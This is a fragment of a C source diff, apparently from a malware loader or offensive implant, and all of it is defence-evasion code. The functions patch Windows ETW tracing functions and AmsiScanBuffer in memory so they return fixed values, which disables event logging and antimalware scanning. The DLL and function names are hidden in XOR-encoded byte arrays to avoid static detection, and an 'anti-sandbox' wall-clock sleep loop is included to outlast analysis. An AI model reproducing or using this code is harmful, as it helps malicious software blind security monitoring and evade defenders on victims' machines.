+// Covers: ntdll!NtTraceEvent, ntdll!EtwEventWrite, ntdll!EtwEventWriteFull,
+//         advapi32!EtwEventWrite. Returns number of patches applied.
+int reapply_etw_patches(void) {
+#if _WIN64
+    const BYTE patch[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3 }; // mov eax,0 ; ret
+#else
+    const BYTE patch[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC2, 0x20, 0x00 }; // mov eax,0 ; ret 0x20
+#endif
+    const unsigned char enc_ntdll[]   = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_nttrace[] = { 0x15, 0x2f, 0x0f, 0x29, 0x3a, 0x38, 0x3e, 0x1e, 0x2d, 0x3e, 0x35, 0x2f };
+    const unsigned char enc_etw[]     = { 0x1e, 0x2f, 0x2c, 0x1e, 0x2d, 0x3e, 0x35, 0x2f, 0x0c, 0x29, 0x32, 0x2f, 0x3e };
+    const unsigned char enc_etw_full[] = { 0x1e, 0x2f, 0x2c, 0x1e, 0x2d, 0x3e, 0x35, 0x2f, 0x0c, 0x29, 0x32, 0x2f, 0x3e, 0x1d, 0x2e, 0x37, 0x37 };
+    const unsigned char enc_advapi32[] = { 0x3a, 0x3f, 0x2d, 0x3a, 0x2b, 0x32, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 };
+
+    int n = 0;
+    if (patch_dll_func_ret(enc_ntdll, sizeof(enc_ntdll), enc_nttrace, sizeof(enc_nttrace), patch, sizeof(patch))) n++;
+    if (patch_dll_func_ret(enc_ntdll, sizeof(enc_ntdll), enc_etw, sizeof(enc_etw), patch, sizeof(patch))) n++;
+    if (patch_dll_func_ret(enc_ntdll, sizeof(enc_ntdll), enc_etw_full, sizeof(enc_etw_full), patch, sizeof(patch))) n++;
+    if (patch_dll_func_ret(enc_advapi32, sizeof(enc_advapi32), enc_etw, sizeof(enc_etw), patch, sizeof(patch))) n++;
+    return n;
+}
+
+// Re-apply AMSI patch (amsi!AmsiScanBuffer -> 0x80070057). amsi.dll is not
+// touched by ntdll unhooking, but kept for completeness if flags indicate it.
+int reapply_amsi_patch(void) {
+#if _WIN64
+    const BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // mov eax,0x80070057 ; ret
+#else
+    const BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00 };
+#endif
+    const unsigned char enc_amsi_dll[]  = { 0x3a, 0x36, 0x28, 0x32, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_amsi_scan[] = { 0x1a, 0x36, 0x28, 0x32, 0x08, 0x38, 0x3a, 0x35, 0x19, 0x2e, 0x3d, 0x3d, 0x3e, 0x29 };
+    return patch_dll_func_ret(enc_amsi_dll, sizeof(enc_amsi_dll), enc_amsi_scan, sizeof(enc_amsi_scan), patch, sizeof(patch)) ? 1 : 0;
+}
+
+// Anti-Sandbox: Sleep Loop - wall-clock delay immune to Sleep() hooking
+void sleep_loop(int seconds) {
+    if (seconds <= 0) return;
+    ULONGLONG total_ms = (ULONGLONG)seconds * 1000ULL;
+    ULONGLONG start = GetTickCount64();
+    while ((GetTickCount64() - start) < total_ms) {
+        Sleep(50);
+    }
+}
